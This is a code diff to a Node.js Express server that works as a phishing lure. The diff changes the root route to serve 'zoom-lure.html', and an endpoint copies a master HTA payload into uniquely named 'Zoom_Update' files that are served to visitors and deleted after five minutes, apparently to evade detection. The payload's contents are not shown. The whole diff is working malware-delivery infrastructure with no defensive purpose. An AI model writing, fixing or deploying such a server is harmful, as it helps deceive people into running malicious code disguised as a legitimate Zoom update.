@@ -6,20 +6,24 @@ const { v4: uuidv4 } = require('uuid');
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// Dynamic paths - works on ANY server environment
+// Dynamic paths
 const PAYLOAD_DIR = path.join(__dirname, 'payload');
 const MASTER_FILE = path.join(PAYLOAD_DIR, 'master.hta');
 
-// Serve static HTML files from root
+// CRITICAL FIX: Serve static files FIRST so index.html loads at root
 app.use(express.static(path.join(__dirname)));
 
-// Generate unique payload endpoint (replaces post.php)
+// ROOT REDIRECT: Automatically send visitors to zoom-lure.html
+app.get('/', (req, res) => {
+    res.sendFile(path.join(__dirname, 'zoom-lure.html'));
+});
+
+// Payload generation endpoint
 app.get('/post.php', (req, res) => {
     if (req.query.route !== 'get-unique-payload') {
         return res.status(404).json({ error: 'Invalid route' });
     }
 
-    // Verify master file exists
     if (!fs.existsSync(MASTER_FILE)) {
         console.error(`[ERROR] Master payload missing at: ${MASTER_FILE}`);
         return res.status(500).json({ 
@@ -29,17 +33,15 @@ app.get('/post.php', (req, res) => {
         });
     }
 
-    // Generate UNIQUE filename using UUID + timestamp
     const uniqueId = uuidv4().split('-')[0];
     const timestamp = Date.now().toString(36);
     const uniqueFilename = `Zoom_Update_${uniqueId}_${timestamp}.hta`;
-    
-    // Copy master to unique file
     const uniquePath = path.join(PAYLOAD_DIR, uniqueFilename);
+    
     try {
         fs.copyFileSync(MASTER_FILE, uniquePath);
         
-        // Auto-delete after 5 minutes to prevent disk fill
+        // Auto-cleanup after 5 minutes
         setTimeout(() => {
             try { fs.unlinkSync(uniquePath); } catch(e) {}
         }, 300000);
@@ -54,11 +56,11 @@ app.get('/post.php', (req, res) => {
     }
 });
 
-// Serve payload files directly
+// Serve payload directory
 app.use('/payload', express.static(PAYLOAD_DIR));
 
 app.listen(PORT, () => {
     console.log(`[ZOOM LURE] Server running on port ${PORT}`);
-    console.log(`[DEBUG] Payload dir: ${PAYLOAD_DIR}`);
+    console.log(`[DEBUG] Root serves: zoom-lure.html`);
     console.log(`[DEBUG] Master file exists: ${fs.existsSync(MASTER_FILE)}`);
 });
